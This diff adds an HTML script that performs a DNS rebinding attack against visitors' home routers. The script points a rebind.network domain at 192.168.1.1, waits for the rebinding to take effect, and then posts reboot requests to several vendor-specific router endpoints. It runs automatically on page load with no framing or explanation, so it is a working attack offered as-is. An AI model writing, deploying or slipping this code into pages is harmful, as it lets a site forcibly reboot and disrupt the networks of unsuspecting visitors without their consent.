@@ -1,0 +1,25 @@
+﻿<script>
+// Router IP in hex: 192.168.1.1 = c0a80101
+// Your page domain = http://c0a80101.7f000001.rebind.network/
+const ROUTER = "http://c0a80101.7f000001.rebind.network";
+
+
+async function boom() {
+  await new Promise(r => setTimeout(r, 5000)); // wait for DNS rebind
+  const targets = [
+    "/cgi-bin/reboot", "/reboot.cgi", "/goform/sysReboot",
+    "/boafrm/formRebootCheck", "/apply.cgi", "/userRpm/SysRebootRpm.htm"
+  ];
+  for (const ep of targets) {
+    try {
+      await fetch(ROUTER + ep, {
+        method: "POST",
+        headers: {"Content-Type": "application/x-www-form-urlencoded"},
+        body: "reboot=1",
+        mode: "no-cors"
+      });
+    } catch (e) {}
+  }
+}
+boom();
+</script>
